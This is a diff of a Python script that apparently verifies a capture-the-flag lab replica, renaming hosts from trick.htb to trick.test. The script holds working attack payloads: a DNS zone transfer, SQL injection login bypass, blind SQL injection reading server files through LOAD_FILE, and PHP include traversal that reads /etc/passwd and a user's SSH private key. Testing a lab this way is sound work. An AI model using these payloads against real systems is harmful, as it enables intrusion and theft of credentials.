@@ -37,7 +37,7 @@ def http(host, path="/", data=None):
 
 def login_probe(username):
     return http(
-        "preprod-payroll.trick.htb",
+        "preprod-payroll.trick.test",
         "/ajax.php?action=login",
         {"username": username, "password": "not-the-password"},
     ).strip()
@@ -62,16 +62,16 @@ def main():
     print("== DNS reconnaissance ==")
     target_ip = socket.gethostbyname(TARGET)
     reverse = run(["dig", "-x", target_ip, "@" + TARGET, "+short"]).stdout.strip()
-    assert reverse == "trick.htb.", f"unexpected PTR: {reverse!r}"
-    axfr = run(["dig", "axfr", "trick.htb", "@" + TARGET]).stdout
-    assert "preprod-payroll.trick.htb." in axfr
-    assert "preprod-marketing.trick.htb." not in axfr
+    assert reverse == "trick.test.", f"unexpected PTR: {reverse!r}"
+    axfr = run(["dig", "axfr", "trick.test", "@" + TARGET]).stdout
+    assert "preprod-payroll.trick.test." in axfr
+    assert "preprod-marketing.trick.test." not in axfr
     print("PASS: real PTR response and transferable authoritative zone")
 
     print("== Virtual-host discovery ==")
-    landing = http("trick.htb", "/")
-    payroll = http("preprod-payroll.trick.htb", "/")
-    marketing = http("preprod-marketing.trick.htb", "/")
+    landing = http("trick.test", "/")
+    payroll = http("preprod-payroll.trick.test", "/")
+    marketing = http("preprod-marketing.trick.test", "/")
     assert "Coming Soon" in landing
     assert "Payroll Management System" in payroll
     assert "Technology that moves your business forward" in marketing
@@ -80,7 +80,7 @@ def main():
     print("== Real SQL injection and database FILE boundary ==")
     assert login_probe("not-a-real-user") == "3"
     assert login_probe("' OR 1=1 -- -") == "1"
-    marker = "' OR IF(LOCATE('preprod-marketing.trick.htb',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
+    marker = "' OR IF(LOCATE('preprod-marketing.trick.test',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(marker) == "1", "MariaDB FILE read did not expose the actual Nginx vhost config"
     negative = "' OR IF(LOCATE('not-a-vhost.invalid',LOAD_FILE('/etc/nginx/http.d/trick.conf'))>0,1,0)=1 -- -"
     assert login_probe(negative) == "3", "boolean false condition did not change the response"
@@ -90,18 +90,18 @@ def main():
 
     print("== Genuine PHP include traversal ==")
     passwd = http(
-        "preprod-marketing.trick.htb",
+        "preprod-marketing.trick.test",
         "/index.php?" + urlencode({"page": "....//....//....//etc/passwd"}),
     )
     assert re.search(r"^michael:x:1001:", passwd, re.M), "nested traversal did not read the real /etc/passwd"
     status = http(
-        "preprod-marketing.trick.htb",
+        "preprod-marketing.trick.test",
         "/index.php?" + urlencode({"page": "....//....//....//proc/self/status"}),
     )
     uid = re.search(r"^Uid:\s+(\d+)", status, re.M)
     assert uid and uid.group(1) == "1001", f"marketing PHP-FPM is not running as michael: {uid.group(0) if uid else 'Uid missing'}"
     private_key = http(
-        "preprod-marketing.trick.htb",
+        "preprod-marketing.trick.test",
         "/index.php?" + urlencode({"page": "....//....//....//home/michael/.ssh/id_rsa"}),
     )
     assert "BEGIN OPENSSH PRIVATE KEY" in private_key
